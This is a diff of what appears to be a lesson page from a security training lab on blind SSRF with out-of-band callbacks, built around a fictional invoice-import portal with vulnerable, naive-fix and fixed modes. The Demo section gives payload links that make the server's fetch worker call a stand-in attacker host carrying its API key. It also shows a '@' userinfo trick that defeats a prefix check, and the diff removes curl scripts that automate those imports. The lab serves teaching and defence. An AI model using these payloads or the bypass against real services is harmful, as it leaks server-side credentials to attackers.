@@ -16,27 +16,41 @@ guide-2-field: secret
 guide-2-submit: default
 guide-3-field: source
 guide-3-submit: default
-guide-7-field: customer
-guide-8-field: secret
+guide-5-field: customer
+guide-6-field: secret
+guide-6-submit: default
+guide-7-field: source
+guide-7-submit: default
+guide-8-field: source
 guide-8-submit: default
-guide-9-field: source
-guide-9-submit: default
+guide-10-field: customer
+guide-11-field: secret
+guide-11-submit: default
 guide-12-field: source
 guide-12-submit: default
-guide-15-field: customer
-guide-16-field: secret
-guide-16-submit: default
-guide-17-field: source
-guide-17-submit: default
-guide-18-field: source
-guide-18-submit: default
-guide-23-field: source
-guide-23-submit: default
+guide-13-field: source
+guide-13-submit: default
+guide-1-why: Anna Berg, an ordinary customer. Her username.
+guide-2-why: Her password. She lands on Import a supplier invoice: paste a link and the worker fetches it later, with Nordvik's Ledgerly API key.
+guide-3-why: A link to the attacker's server. "Thanks. We will import the invoice in a few minutes." The page shows nothing more, but the trace gets a second line a moment later: the worker's GET to 198.51.100.20:8000 (internet), with the Ledgerly API key.
+guide-4-why: The attacker's own callbacks page. One row from 198.51.100.10, the worker, and its Authorization header is marked: Bearer DEMO-LEDGERLY-API-KEY-NOT-REAL. Nordvik's key to its books.
+guide-5-why: Naive insists the link starts with Ledgerly's invoice address. Each mode has its own sign-in.
+guide-6-why: Her password.
+guide-7-why: The same link to the collector: "We import invoices from Ledgerly only." The plain link fails now.
+guide-8-why: Ledgerly's address before an @ is only the user name: the host is the attacker's. The link starts as it must: "Thanks."
+guide-9-why: The callbacks page for this mode: the worker's row again, with the key. The plain link never arrived.
+guide-10-why: Fixed imports only from invoices.ledgerly.example, and checks the link before anything is queued. The same sign-in.
+guide-11-why: Her password.
+guide-12-why: The @ link: "We import invoices only from invoices.ledgerly.example." Userinfo is refused at once, and nothing is queued.
+guide-13-why: The real invoice host: "Thanks." The trace shows the pinned GET to 198.51.100.80: the key goes to the one host it belongs to.
+guide-14-why: The callbacks page for Fixed: "No callbacks for fixed yet." The attacker heard nothing.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html
 source: fetcher/src/variants/ssrf-blind-callback
 ---
 
 ## What
+
+![The A10 network: the invoice link goes to the portal, the portal hands it to the fetch worker, and the worker calls the attacker at 198.51.100.20:8000 on the stand-in internet, carrying the Ledgerly key](/img/diagrams/a10-ssrf-blind-callback.svg)
 
 Customers can import a supplier invoice from a link. Under Import invoice they paste the address, the
 portal hands it to Nordvik's fetch worker, and the page answers "Thanks. We will import the invoice in
@@ -51,8 +65,9 @@ link points at a server the attacker runs, the request, and the key with it, arr
 attacker never sees a response; the request itself is the leak. This is how out-of-band callbacks
 confirm and exploit SSRF where nothing is shown.
 
-The attacker's server is the collector, on the stand-in internet at `198.51.100.20:8000`. Open
-`http://{{collector}}/` in a browser to watch it: its page lists every request it receives.
+The attacker's server is the collector, on the stand-in internet at `198.51.100.20:8000`. Its callbacks
+page lists every request that reaches `/oob/<mode>/`, newest first, and the Demo opens it in the Victim
+pane.
 
 ## Demo
 
@@ -74,133 +89,86 @@ She lands on Import a supplier invoice. Paste a link to the attacker's server:
 http://198.51.100.20:8000/oob/vulnerable/NV-2026-0042.pdf
 ```
 
-"Thanks. We will import the invoice in a few minutes." Nothing else, and nothing in the page tells the
-attacker what happened. A moment later the collector has a line. From the attacker box, the same
-import as Anna:
+"Thanks. We will import the invoice in a few minutes." Nothing else: the page tells the attacker
+nothing. But watch the trace: a second line appears a moment later, when the job runs: `fetch worker →
+198.51.100.20:8000 (internet): curl GET http://198.51.100.20:8000/oob/vulnerable/… with the Ledgerly API
+key → 200`. The attacker's server saw that request. Its callbacks page, in the Victim pane:
 
-```attacker-terminal
-curl -s -c ~/vulnerable.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-blind-callback/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
+```attacker-web
+loot/oob
 ```
 
-```attacker-terminal
-curl -s -b ~/vulnerable.jar http://portal:3000/v/ssrf-blind-callback/vulnerable/invoices/import --data-urlencode source=http://198.51.100.20:8000/oob/vulnerable/NV-2026-0042.pdf | grep -o 'Thanks[^<]*'
-```
-
-```attacker-terminal
-sleep 2; grep oob/vulnerable ~/collector.log
-```
-
-The line comes from `198.51.100.10`, the worker's address on the stand-in internet, and it carries
-`Authorization: Bearer DEMO-LEDGERLY-API-KEY-NOT-REAL`: Nordvik's key to Ledgerly, with which an
-attacker reads (and in a real account changes) Nordvik's books. The collector's page at
-`http://{{collector}}/` shows the same line.
+One row, from `198.51.100.10`, the worker's address on the stand-in internet, and its Authorization
+column is marked: `Bearer DEMO-LEDGERLY-API-KEY-NOT-REAL`. Nordvik's key to Ledgerly, with which an
+attacker reads (and in a real account changes) Nordvik's books.
 
 **2. Naive fix.** Switch to *Naive fix* (press `2`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+sign-in.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-The developer insists that a link must start with
-Ledgerly's invoice address. The same link to the collector:
+The developer insists that a link must start with Ledgerly's invoice address. The same link to the
+collector:
 
 ```victim
 http://198.51.100.20:8000/oob/naive/NV-2026-0042.pdf
 ```
 
-"We import invoices from Ledgerly only." From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/naive.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-blind-callback/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-blind-callback/naive/invoices/import --data-urlencode source=http://198.51.100.20:8000/oob/naive/NV-2026-0042.pdf | grep -o 'We import invoices from Ledgerly only[.]'
-```
-
-The check works on text, and in a link the text before an `@` is not the host: it is the user name.
-With Ledgerly's address as the "user", the link starts as it must and goes to the attacker:
+"We import invoices from Ledgerly only." The check works on text, and in a link the text before an `@`
+is not the host: it is the user name. With Ledgerly's address as the "user", the link starts as it must
+and goes to the attacker:
 
 ```victim
 http://invoices.ledgerly.example@198.51.100.20:8000/oob/naive/NV-2026-0042.pdf
 ```
 
-"Thanks. We will import the invoice in a few minutes." The collector:
+"Thanks. We will import the invoice in a few minutes." The callbacks page for this mode:
 
-```attacker-terminal
-curl -s -b ~/naive.jar http://portal:3000/v/ssrf-blind-callback/naive/invoices/import --data-urlencode source=http://invoices.ledgerly.example@198.51.100.20:8000/oob/naive/NV-2026-0042.pdf | grep -o 'Thanks[^<]*'
+```attacker-web
+loot/oob
 ```
 
-```attacker-terminal
-sleep 2; grep oob/naive ~/collector.log
-```
+The worker's row again, with the key: one row, for the `user@host` link. The plain link was refused and
+never arrived.
 
-A line for each `user@host` import (the Victim paste and this curl), from the worker, with the key
-again: the plain link was refused and never arrived.
-
-**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again: each mode has its own
-sign-in. Her username:
+**3. Fixed.** Switch to *Fixed* (press `3`) and sign in as Anna again.
 
 ```victim
 anna.berg
 ```
 
-and her password:
-
 ```victim
 midsommar-pole-7
 ```
 
-Both links are refused at once, the plain one and the one
-with the `@`:
-
-```victim
-http://198.51.100.20:8000/oob/fixed/NV-2026-0042.pdf
-```
+The link with the `@`:
 
 ```victim
 http://invoices.ledgerly.example@198.51.100.20:8000/oob/fixed/NV-2026-0042.pdf
 ```
 
-"We import invoices only from invoices.ledgerly.example." One text for both, and the page answers
-before anything is queued. From the attacker box:
-
-```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/ssrf-blind-callback/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-blind-callback/fixed/invoices/import --data-urlencode source=http://198.51.100.20:8000/oob/fixed/NV-2026-0042.pdf | grep -o 'We import invoices only from invoices[.]ledgerly[.]example[.]'
-```
-
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-blind-callback/fixed/invoices/import --data-urlencode source=http://invoices.ledgerly.example@198.51.100.20:8000/oob/fixed/NV-2026-0042.pdf | grep -o 'We import invoices only from invoices[.]ledgerly[.]example[.]'
-```
-
-```attacker-terminal
-sleep 3; grep -c oob/fixed ~/collector.log; true
-```
-
-The count is 0: the collector heard nothing. The real invoice host still works:
+"We import invoices only from invoices.ledgerly.example." The plain link gets the same text, and the page
+answers before anything is queued. The real invoice host still works:
 
 ```victim
 http://invoices.ledgerly.example/nordvik/NV-2026-0042.pdf
 ```
 
-```attacker-terminal
-curl -s -b ~/fixed.jar http://portal:3000/v/ssrf-blind-callback/fixed/invoices/import --data-urlencode source=http://invoices.ledgerly.example/nordvik/NV-2026-0042.pdf | grep -o 'Thanks[^<]*'
+"Thanks. We will import the invoice in a few minutes." The trace then shows the fetch, `pinned GET
+http://invoices.ledgerly.example/nordvik/…` to `198.51.100.80`: the key goes to the one host it belongs
+to. And the attacker's callbacks page:
+
+```attacker-web
+loot/oob
 ```
 
-"Thanks. We will import the invoice in a few minutes." The trace then shows the
-fetch, `pinned GET http://invoices.ledgerly.example/nordvik/…` to `198.51.100.80`: the key goes to the
-one host it belongs to.
+"No callbacks for fixed yet." The attacker heard nothing.
 
 ## Why
 
